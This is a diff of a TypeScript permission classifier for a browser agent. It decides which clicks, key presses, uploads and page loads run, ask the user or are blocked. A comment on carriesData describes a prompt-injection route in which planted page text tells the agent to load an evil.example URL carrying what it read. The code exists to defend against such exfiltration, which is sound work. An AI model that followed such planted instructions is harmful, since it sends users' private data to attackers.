@@ -3,24 +3,29 @@
  * decide whether it runs, waits for the user, or is blocked.
  *
  *   read     looking around: navigate, snapshot, scroll, read-only REPL
- *   change   ordinary edits: typing, choosing, dragging, clicking "Next"
- *   risky    only what is actually dangerous: reaching other people (send, post, reply, share, invite),
- *            what cannot be undone (delete, discard, cancel an account or order, a final hand-in),
- *            uploads, and an element nobody could identify. Submitting an answer, signing up,
- *            confirming, archiving, removing a filter or a cart item are ordinary changes.
- *   payment  money and passwords, and anything that moves a checkout or password form forward:
- *            always asks, even in Skip confirmation. Filling a saved card (fill_card) is one.
+ *   change   ordinary steps, everything not named below: typing, choosing, dragging, "Next", "Submit
+ *            answer", "Continue to your details", a button that opens a form or a menu
+ *   risky    the point of no return: it reaches other people, cannot be undone, gives access, hands
+ *            in something final, or commits to a booking. In Guard these get a second look against
+ *            what the user asked for (guard-check.ts), and a card only when that does not settle it.
+ *   payment  the click that spends money, or changes a password: always asks, even in Skip.
  *
- * sign_in and fill_code are ordinary changes (fill-tools.ts, fillKind): the logins are the user's own.
+ * Judged by facts of the page as well as words: "Book" on a page with no way to pay opens a form,
+ * and "Reply" with nothing written opens a box. sign_in and fill_code are ordinary changes
+ * (fill-tools.ts, fillKind): the logins are the user's own.
  */
 
 import { appTool } from "../apps/index";
 import type { ToolCall } from "../models/types";
+import { advances, changesPassword, effectOf, isOpener, isWallet, moneyOf, type Effect } from "./guard-words";
 
+export type { Effect } from "./guard-words";
 export type Mode = "ask" | "guard" | "skip";
 export type Kind = "read" | "change" | "risky" | "payment";
 export type SiteRule = "allow" | "ask" | "never";
 export type Decision = "run" | "ask" | "block";
+/** A call's kind, and for a risky one what makes it so. */
+export type Judgement = { kind: Kind; effect?: Effect };
 /**
  * `expanded` is set when the element opens and closes something, such as a menu. `editable` is
  * false when the focus is the page itself or an element that takes no typing (a game's canvas).
@@ -35,131 +40,117 @@ export type Target = { role: string; name: string; expanded?: boolean; editable?
  */
 export type EnterField = { words: string; multiline: boolean; search: boolean; submit: string; post: boolean; cell?: boolean };
 
-/** What the page around an action looks like: a checkout, a password change, and the field Enter acts in. */
-export type PageContext = { payment?: boolean; passwordChange?: boolean; field?: EnterField; confirm?: string | null };
+/**
+ * What the page around an action looks like (page-facts.ts). `payment`: it shows a way to pay.
+ * `draft`: something is written in a text box, that a Reply or Post would send; undefined when not
+ * known. `cart`: a shopping cart. `file`: whose file an upload sends. `linked`: the address is a
+ * link on a page the agent has open, so it carries nothing the agent added.
+ */
+export type PageContext = {
+  payment?: boolean; passwordChange?: boolean; draft?: boolean; cart?: boolean;
+  field?: EnterField; confirm?: string | null; file?: "made" | "secret" | "other"; linked?: boolean;
+};
 
 // A batch or script is judged action by action as it runs (agent/session.ts callTool), so the batch itself is a read.
-const READ_TOOLS = new Set(["navigate", "snapshot", "find", "screenshot", "scroll", "hover", "wait_for", "back", "tabs", "open_tab", "switch_tab", "downloads", "read_download", "batch", "script", "done", "read_document", "network"]);
+// The REPL runs in a read-only sandbox (src/page/repl.ts); writes go through the other tools.
+const READ_TOOLS = new Set(["navigate", "snapshot", "find", "screenshot", "scroll", "hover", "wait_for", "back", "tabs", "open_tab", "switch_tab", "downloads", "read_download", "batch", "script", "read_pages", "done", "read_document", "network", "repl"]);
 /** Tools that load an address: a read only while the address carries no payload (carriesData). */
 const URL_TOOLS = new Set(["navigate", "open_tab", "read_document"]);
+/** Changes whatever they act on: a file in the chat's own folder touches nothing outside it (spec 7.4). */
+const CHANGE_TOOLS = new Set(["write_file", "save_pdf", "make_zip", "select"]);
 /**
  * Reads that touch no page, so a site's "never" rule does not stop them: without this, an agent
  * whose tab sits on a blocked site could not even finish.
  */
-export const OFF_PAGE = new Set(["done", "tabs", "switch_tab", "downloads", "read_download", "batch", "script"]);
+export const OFF_PAGE = new Set(["done", "tabs", "switch_tab", "downloads", "read_download", "batch", "script", "read_pages"]);
 const MAX_QUERY = 200;
 const MAX_QUERY_VALUE = 120;
 
-const RISKY = new RegExp(
-  `\\b(?:${[
-    // Reaches other people or the public.
-    "send|post|publish|go live|push live|make live|deploy|share|invite|reply|forward|transfer",
-    // Cannot be undone.
-    "delete|erase|discard|trash|deactivate|close (my |your |the )?account",
-    "cancel (my |your |the |this )?(account|subscription|membership|order|reservation|booking|appointment)",
-    "remove (this |the )?(members?|users?|people|person|collaborators?|access|account|admin|everyone)",
-    "leave (the |this )?(group|team|organi[sz]ation|workspace|server|channel|meeting)",
-    // A final hand-in, not an answer on a practice page.
-    "turn in|hand in|submit (my |your |the |this |an? )?(application|assignment|homework|exam|test|claim|report|request|proposal|essay|paper|submission|entry|for (review|grading))",
-  ].join("|")})\\b`,
-  "i",
-);
-/**
- * A bare "Subscribe" (a newsletter, a channel) signs up like "Sign up" does: risky. It is a payment
- * when it commits ("Subscribe now", "Yes, subscribe") or names a price (SUBSCRIBE with MONEY).
- */
-const PAYMENT =
-  /\b(pay|buy|purchase|checkout|check out|place (your )?order|submit (your )?(order|payment)|make (a |your )?payment|complete (your )?(order|purchase|booking|reservation|payment|checkout)|reserve|request to book|book( now| it)?|confirm (and|&) pay|confirm (your )?(booking|purchase|payment|order|reservation)|subscribe (now|today)|yes,? subscribe|donate|start (your )?(free )?trial|upgrade|pre[- ]?order|rent (it|this|the|now|for))\b/i;
-const SUBSCRIBE = /\bsubscribe\b/i;
-const MONEY = /[$€£¥₹]\s?\d|\d\s?(usd|eur|gbp|inr|jpy)\b/i;
-/** A button that is a price ("$9.99") or charges one ("Get it for $4.99", "Continue ($19.99)"). */
-const PRICE_ONLY = /^\s*(price:?\s*)?(us|ca|a)?[$€£¥₹]\s?\d[\d,.]*\s*$/i;
-const FOR_PRICE = /\bfor\s*(us|ca|a)?[$€£¥₹]\s?\d/i;
-const PASSWORD = /\b(change|update|reset|save|set) (your |the )?password\b/i;
-/** Buttons that move a checkout or a password form forward. */
-const ADVANCES = /\b(continue|next|confirm|complete|submit|save|update|done|apply|finish|proceed|place|order|pay|book|reserve|change|set|verify)\b/i;
 const SEARCHY = /search|find|filter|lookup/i;
 /** Boxes whose Enter sends to other people: a message, comment, reply or post. "Post code" and "Postal code" are addresses. */
 const COMPOSER = /\b(message|comment|reply|posts?\b(?!\s*code)|tweet|chat\b|dm\b|compose|caption|review|what'?s (on your mind|happening)|write (a|an|your|something)|say something)/i;
+/** Editors where Enter starts a new line, whatever else they are called: an email's body, a document. */
+const NEW_LINE = /\b(message|email) body\b|\bdocument\b|\btext editor\b|\bdescription\b/i;
 /** Roles of single fields that take typing; Enter in one only submits its form, if it has one. */
 const FIELDS = new Set(["textbox", "searchbox", "combobox", "spinbutton", "input"]);
 /** Roles Enter activates like a click. */
 const PRESSABLE = new Set(["button", "link", "menuitem", "tab", "option", "checkbox", "radio", "switch", "treeitem"]);
+/** Roles Space activates; on a link it only scrolls the page. */
+const SPACE_PRESSES = new Set(["button", "menuitem"]);
 /** Toggles that can be native inputs, where Enter also submits their form. */
 const TOGGLES = new Set(["checkbox", "radio", "switch"]);
-/**
- * Words that look like payments but name something: a day in a hotel's date picker ("11, Wednesday,
- * November 2026. Select as checkout date.") and a store's page-title suffix ("Monitors - Best Buy").
- */
-const STORE_SUFFIX = /\s[-|–—]\s*best buy\s*$/i;
-const STAY_DATE = /\b(select(ed)?|chosen?) as (the )?check[- ]?(in|out) date\b/gi;
-/** A day in a date picker names its weekday or month ("11, Wednesday, November 2026"). */
-const CALENDAR_DAY = /\b(monday|tuesday|wednesday|thursday|friday|saturday|sunday|january|february|march|april|may|june|july|august|september|october|november|december)\b/i;
-/**
- * Putting something in a cart only fills the cart, even beside its price ("Add to Bag - $100.00"):
- * checking out is what pays. Not "Add to order": that can charge an order already placed.
- */
-const TO_CART = /\badd( it| this| them| one| all| items?)? to (my |your |the )?(cart|bag|basket|trolley)\b/gi;
-/**
- * A link opens a page. In its label the store's name is a name ("Best Buy® - $100 Gift Card"),
- * and "Book" or "Reserve" after a word like "the" is a title ("The Book of Mormon"). Anywhere
- * else those words still book ("Book a table").
- */
-const STORE_NAME = /\bbest buy\b/gi;
-const LINK_BOOKING = /(?<!\bto )\b(book|reserve)\b(?! (now|it)\b)/gi;
-const TITLE_WORD = /\b(the|a|an|this|that|my|your|our|his|her|their)\s+$/i;
-/** Purchase words that keep a menu button asking: opening a menu never needs them. */
-const PURCHASE = /\b(pay|buy|purchase|checkout|check out|order|donate|confirm|complete)\b/i;
+/** Roles whose click only selects an option; the form's own button is what commits it. */
+const CHOICES = new Set(["radio", "checkbox", "menuitemradio", "menuitemcheckbox", "option", "tab"]);
+/** Roles that act when clicked. */
+const ACTS = new Set(["button", "link", "menuitem"]);
+
+const READ: Judgement = { kind: "read" };
+const CHANGE: Judgement = { kind: "change" };
+const PAYMENT: Judgement = { kind: "payment" };
+const risky = (effect: Effect): Judgement => ({ kind: "risky", effect });
+
+const ORDER: Kind[] = ["read", "change", "risky", "payment"];
+const stricter = (a: Judgement, b: Judgement): Judgement => (ORDER.indexOf(a.kind) >= ORDER.indexOf(b.kind) ? a : b);
+
+/** judge without the reason, for callers that need only the kind. */
+export function classify(call: ToolCall, target?: Target, page: PageContext = {}, drop?: Target): Kind {
+  return judge(call, target, page, drop).kind;
+}
+
+/** A checkout or a password form, where an action nobody could name asks. */
+const guarded = (page: PageContext): boolean => Boolean(page.payment || page.passwordChange);
 
 /**
  * `drop` is where a drag ends (its `to` element). A drag is judged as a click on its source and,
- * when it has one, a click on what it is dropped on; the stricter of the two wins. A drop target
- * that could not be identified counts as risky.
+ * when it has one, a click on what it is dropped on; the stricter of the two wins.
  */
-export function classify(call: ToolCall, target?: Target, page: PageContext = {}, drop?: Target): Kind {
-  const guarded = Boolean(page.payment || page.passwordChange);
+export function judge(call: ToolCall, target?: Target, page: PageContext = {}, drop?: Target): Judgement {
   const app = appTool(call.name);
-  if (app) return app.kind(call.args);
-  if (URL_TOOLS.has(call.name)) return carriesData(String(call.args.url ?? "")) ? "risky" : "read";
-  if (READ_TOOLS.has(call.name)) return "read";
-  // The REPL runs in a read-only sandbox (src/page/repl.ts); writes go through the other tools.
-  if (call.name === "repl") return "read";
-  if (call.name === "upload") return "risky";
-  if (call.name === "fill_card") return "payment";
-  if (call.name === "sign_in" || call.name === "fill_code") return "risky";
-  // A file in the chat's own folder touches nothing outside it (spec 7.4).
-  if (call.name === "write_file" || call.name === "save_pdf" || call.name === "make_zip") return "change";
-  // A click at a point is judged by what is under it; with nothing known there, it asks.
-  if (call.name === "click_at") return guarded ? "payment" : target ? clickKind(target, false) : "risky";
-  // Typing at the focus only fills the cell or field it is in; Enter (press) is what commits.
-  if (call.name === "type_text") return guarded ? "payment" : "change";
-  if (call.name === "select" || (call.name === "type" && !call.args.submit)) return "change";
-  if (call.name === "drag") {
-    const source = clickKind(target, guarded);
-    if (call.args.to !== undefined) return stricter(source, drop ? clickKind(drop, guarded) : "risky");
-    // A drag by pixels (drawing, moving a map, a game, a slider) is judged by what is dragged.
-    return source;
+  if (app) return { kind: app.kind(call.args) };
+  if (URL_TOOLS.has(call.name)) return carriesData(String(call.args.url ?? "")) && !page.linked ? risky("address") : READ;
+  if (READ_TOOLS.has(call.name)) return READ;
+  if (CHANGE_TOOLS.has(call.name)) return CHANGE;
+  switch (call.name) {
+    case "upload":
+      // A key, certificate or .env never leaves the Mac without the user, in any mode.
+      if (page.file === "secret") return PAYMENT;
+      // Upload presses a button that is no file input, to see whether it opens the picker: it is judged as that press too.
+      return stricter(page.file === "made" ? CHANGE : risky("upload"), target ? clickKind(target, page) : CHANGE);
+    case "fill_card":
+      return PAYMENT;
+    case "click_at":
+      return clickKind(target, page);
+    case "type_text":
+      // Typing at the focus only fills the field it is in; Enter is what commits.
+      return guarded(page) && /\n/.test(String(call.args.text ?? "")) ? PAYMENT : CHANGE;
+    case "type":
+      return call.args.submit ? enterKind(call, target, page) : CHANGE;
+    case "press":
+      if (isEnter(call)) return enterKind(call, target, page);
+      // Space presses a focused button too.
+      return isSpace(call) && target && SPACE_PRESSES.has(target.role) ? clickKind(target, page) : CHANGE;
+    case "drag": {
+      const source = clickKind(target, page);
+      // A drag by pixels (drawing, moving a map, a game, a slider) is judged by what is dragged.
+      if (call.args.to === undefined) return source;
+      return stricter(source, drop ? clickKind(drop, page) : risky("unknown"));
+    }
+    case "click": {
+      const kind = clickKind(target, page);
+      if (!call.args.confirm) return kind;
+      // OK on the page's own question is judged by what it asks; an unseen question gets the second look.
+      return stricter(kind, page.confirm ? questionKind(page.confirm, page) : risky("unknown"));
+    }
+    default:
+      return risky("unknown");
   }
-  if (call.name === "press" && !isEnter(call)) return "change";
-  if (call.name === "press" || call.name === "type") {
-    // Enter, or typing with submit: on a checkout or password page it moves the form forward.
-    return guarded ? "payment" : enterKind(target, page.field);
-  }
-  if (call.name === "hover") return "read";
-  if (call.name === "click") {
-    const kind = clickKind(target, guarded);
-    if (!call.args.confirm) return kind;
-    // Saying OK to the page's question is judged by its words, like a button with them; an unseen question asks.
-    return stricter(kind, page.confirm ? clickKind({ role: "button", name: page.confirm }, guarded) : "risky");
-  }
-  return "risky";
 }
 
 /**
  * An address that could carry data out: a long query and fragment, or one long query value. Text
  * a page planted can tell the agent to open https://evil.example/?d=<what it read>; loading that
- * address sends the data without any click, so it asks like a send does. Ordinary links and
- * searches stay well under these lengths.
+ * address sends the data without any click. Ordinary links and searches stay under these lengths,
+ * and a longer one gets the second look unless it is a link on a page the agent has open.
  */
 export function carriesData(raw: string): boolean {
   const trimmed = raw.trim();
@@ -174,52 +165,92 @@ export function carriesData(raw: string): boolean {
 }
 
 /**
- * Enter in a field. It sends when the field is a message, comment or post box, or a multi-line
+ * Enter in a field. It sends when the field is a message, comment or post box, or an unnamed rich
  * editor (chat boxes send on Enter); otherwise it presses the form's submit button, if there is
  * one, and is judged as a click on that. Searching, places, dates and times are changes. Enter on
- * a focused button or link clicks it. With nothing known about the focus or the field, it asks.
+ * a focused button or link clicks it. On a page that can take a payment, Enter is judged by the
+ * button it presses, and asks when that is not known.
  */
-function enterKind(target: Target | undefined, field?: EnterField): Kind {
-  if (!target) return "risky";
+function enterKind(call: ToolCall, target: Target | undefined, page: PageContext): Judgement {
+  const { field } = page;
+  if (!target) return guarded(page) ? PAYMENT : risky("unknown");
   // Focus on the page or on something that takes no typing: Enter reaches only the page's own key
   // handlers (a game, a slideshow). No field, so nothing is sent.
-  if (target.editable === false && !PRESSABLE.has(target.role)) return "change";
-  const pressed = field?.submit ? clickKind({ role: "button", name: field.submit }, false) : "change";
-  if (PRESSABLE.has(target.role)) return TOGGLES.has(target.role) ? stricter(clickKind(target, false), pressed) : clickKind(target, false);
+  if (target.editable === false && !PRESSABLE.has(target.role)) return CHANGE;
+  const pressed = field?.submit ? clickKind({ role: "button", name: field.submit }, page) : CHANGE;
+  if (PRESSABLE.has(target.role)) return TOGGLES.has(target.role) ? stricter(clickKind(target, page), pressed) : clickKind(target, page);
+  const searchField = target.role === "searchbox" || SEARCHY.test(target.name) || Boolean(field?.search);
+  if (guarded(page) && !searchField) return field?.submit ? pressed : PAYMENT;
   // A spreadsheet cell or Name box: Enter commits the cell or moves to one, it sends nothing.
-  if (field?.cell) return "change";
-  const searchField = target.role === "searchbox" || target.role === "combobox" || SEARCHY.test(target.name) || Boolean(field?.search);
-  if (searchField) return "change";
-  if (COMPOSER.test(`${target.name} ${field?.words ?? ""}`) || field?.multiline) return "risky";
-  // A field the page would not describe could be a chat box: it asks, as before.
-  if (!FIELDS.has(target.role) || !field) return "risky";
+  if (field?.cell || searchField || target.role === "combobox") return CHANGE;
+  const words = `${target.name} ${field?.words ?? ""}`;
+  // Command+Enter and Control+Enter are how editors send; plain Enter there starts a new line.
+  if (field?.multiline && isSendCombo(call)) return risky("send");
+  if (field?.multiline && NEW_LINE.test(words)) return CHANGE;
+  if (COMPOSER.test(words) || (field?.multiline && !target.name.trim())) return risky("send");
+  if (field?.multiline) return CHANGE;
+  // A field the page would not describe could be a chat box.
+  if (!FIELDS.has(target.role) || !field) return risky("unknown");
   // A single-line field that is not a message box only fills in its form (an answer, a name).
-  return field.submit ? stricter("change", pressed) : "change";
+  return pressed;
 }
 
-/** Roles whose click only selects an option; the form's own button is what commits it. */
-const CHOICES = new Set(["radio", "checkbox", "menuitemradio", "menuitemcheckbox", "option", "tab"]);
+/** A day in a date picker starts with its number or name ("11, Wednesday, November 2026. Select as checkout date."). */
+const CALENDAR_DAY = /^[^\w$€£¥₹]*(\d{1,2}\b(?!\s*(items?|files?)|[- ]click)|(mon|tues|wednes|thurs|fri|satur|sun)day\b|(january|february|march|april|may|june|july|august|september|october|november|december)\b)/i;
+/**
+ * A label that asks a question is an FAQ entry that opens its answer ("Where should I submit my
+ * transcript?", "Can I pay later?"), not a command.
+ */
+const QUESTION = /^\s*(how|what|where|when|why|who|which|can|could|do|does|is|are|should|will|may)\b[^?]*\?\W*$/i;
 
-function clickKind(target: Target | undefined, guarded: boolean): Kind {
-  if (!target) return "risky";
-  // "Drop-off at a Best Buy store" is a choice, not a purchase.
-  if (CHOICES.has(target.role)) return "change";
-  const day = CALENDAR_DAY.test(target.name) ? target.name.replace(STAY_DATE, " ") : target.name;
-  // A price next to a stripped date phrase ("Extend check-out date ($30)") still charges.
-  if (day !== target.name && MONEY.test(target.name)) return "payment";
-  const named = (target.role === "link" && !guarded ? linkWords(day) : day).replace(STORE_SUFFIX, " ");
-  // A one-word menu button ("Book", "Subscribe") only opens its items, each judged when it is
-  // clicked. "Subscribe now" or "Book now" commits, so longer labels get the usual rules.
-  const word = /^\s*\w+\s*$/.test(named);
-  const menu = target.expanded !== undefined && !guarded && word && !PURCHASE.test(named);
-  if (menu) return "change";
-  const cart = !guarded && new RegExp(TO_CART.source, "i").test(named);
-  const name = cart ? named.replace(TO_CART, " ") : named;
-  const priced = MONEY.test(name) && SUBSCRIBE.test(name);
-  if (PAYMENT.test(name) || PASSWORD.test(name) || priced || (!cart && charges({ ...target, name }, guarded))) return "payment";
-  if (guarded && ADVANCES.test(name)) return "payment";
-  if (RISKY.test(name) && !isListing(target.role, name) && !QUESTION.test(name)) return "risky";
-  return "change";
+/**
+ * A click that changes a password. A link named "Change password" usually opens the form, so a
+ * link counts only on the form itself, as a short command: some sites style one as the button.
+ */
+function sendsPassword(role: string, name: string, page: PageContext): boolean {
+  if (role !== "link") return changesPassword(name) || Boolean(page.passwordChange && advances(name));
+  return Boolean(page.passwordChange) && (changesPassword(name) || (advances(name) && name.trim().split(/\s+/).length <= 2));
+}
+
+function clickKind(target: Target | undefined, page: PageContext): Judgement {
+  if (!target?.name.trim()) return namelessKind(target, page);
+  const { role, name } = target;
+  // "Drop-off at a Best Buy store" is a choice, not a purchase, and a click in a "Comment" box only puts the cursor there.
+  if (CHOICES.has(role) || FIELDS.has(role) || CALENDAR_DAY.test(name) || QUESTION.test(name)) return CHANGE;
+  if (sendsPassword(role, name, page)) return PAYMENT;
+  if (isListing(role, name)) return CHANGE;
+  // A menu button only opens its items, each judged when it is clicked; a link opens its page.
+  const menu = target.expanded !== undefined;
+  if (isWallet(name, role === "link", Boolean(page.payment))) return PAYMENT;
+  const money = moneyOf(name, Boolean(page.payment));
+  if (money === "pays") return PAYMENT;
+  if (money === "books") return menu || (role === "link" && !page.payment) ? CHANGE : risky("book");
+  const effect = effectOf(name, page.draft);
+  // A Send or Publish that also opens a menu (a split button) can still send.
+  if (!effect || (menu && isOpener(name))) return CHANGE;
+  // Taking something out of a shopping cart is undone by adding it again.
+  return effect === "delete" && page.cart ? CHANGE : risky(effect);
+}
+
+/**
+ * A click on something with no name: a canvas, a drawing, an icon. It could only send something
+ * when something is written, so without that it is a step like any other. On a checkout or
+ * password form an unnamed button asks.
+ */
+function namelessKind(target: Target | undefined, page: PageContext): Judgement {
+  if (target && !ACTS.has(target.role)) return CHANGE;
+  if (guarded(page)) return PAYMENT;
+  return page.draft === false ? CHANGE : risky("unknown");
+}
+
+/** The page's own question ("Delete this draft? This can't be undone."), judged sentence by sentence. */
+function questionKind(question: string, page: PageContext): Judgement {
+  return question
+    .split(/(?<=[.?!])\s+/)
+    .map((part) => part.replace(/^(are you sure )?((do|would) )?(you )?(want |like )?(to )?/i, "").replace(/\?+$/, "").trim())
+    .filter(Boolean)
+    .map((name) => clickKind({ role: "button", name }, { ...page, draft: page.draft ?? true }))
+    .reduce(stricter, CHANGE);
 }
 
 /**
@@ -231,18 +262,6 @@ export function isLocalHost(host: string): boolean {
   if (process.env.PERCH_GUARD_LOCALHOST === "0") return false;
   const h = host.toLowerCase().replace(/^\[|\]$/g, "");
   return h === "localhost" || h.endsWith(".localhost") || h === "::1" || h === "0.0.0.0" || /^127\.\d+\.\d+\.\d+$/.test(h);
-}
-
-/**
- * A label that asks a question is an FAQ entry that opens its answer ("Where should I submit my
- * transcript?"), not a command. "Ready to submit?" does not start with a question word, so it still asks.
- */
-const QUESTION = /^\s*(how|what|where|when|why|who|which|can|could|do|does|is|are|should|will|may)\b[^?]*\?\W*$/i;
-
-/** A link's label without its store names, and without booking words that are part of a title (LINK_BOOKING). */
-function linkWords(label: string): string {
-  const name = label.replace(STORE_NAME, " ");
-  return name.replace(LINK_BOOKING, (word: string, ...rest: unknown[]) => (TITLE_WORD.test(name.slice(0, rest.at(-2) as number)) ? " " : word));
 }
 
 /**
@@ -262,23 +281,13 @@ function isListing(role: string, name: string): boolean {
   return LISTINGS.has(role) && name.trim().split(/\s+/).length > COMMAND_WORDS;
 }
 
-const ORDER: Kind[] = ["read", "change", "risky", "payment"];
-const stricter = (a: Kind, b: Kind): Kind => (ORDER.indexOf(a) >= ORDER.indexOf(b) ? a : b);
-
-/**
- * A money amount alone is not a payment: filters ("Under $25,000"), salary bands and price labels
- * carry one too. It counts on a checkout page, or on a button that charges it.
- */
-function charges(target: Target, guarded: boolean): boolean {
-  if (!MONEY.test(target.name)) return false;
-  if (guarded) return true;
-  if (target.role !== "button") return false;
-  return PRICE_ONLY.test(target.name) || FOR_PRICE.test(target.name) || ADVANCES.test(target.name);
-}
-
 function isEnter(call: ToolCall): boolean {
   return /(^|\+)enter$/i.test(String(call.args.key ?? ""));
 }
+
+const isSpace = (call: ToolCall): boolean => /(^|\+)(space| )$/i.test(String(call.args.key ?? ""));
+
+const isSendCombo = (call: ToolCall): boolean => /^(meta|control|ctrl|cmd|command)\+enter$/i.test(String(call.args.key ?? ""));
 
 /** A "never" site is blocked even for reads, so the agent cannot open or read it either. */
 export function needsApproval(mode: Mode, kind: Kind, siteRule?: SiteRule): Decision {
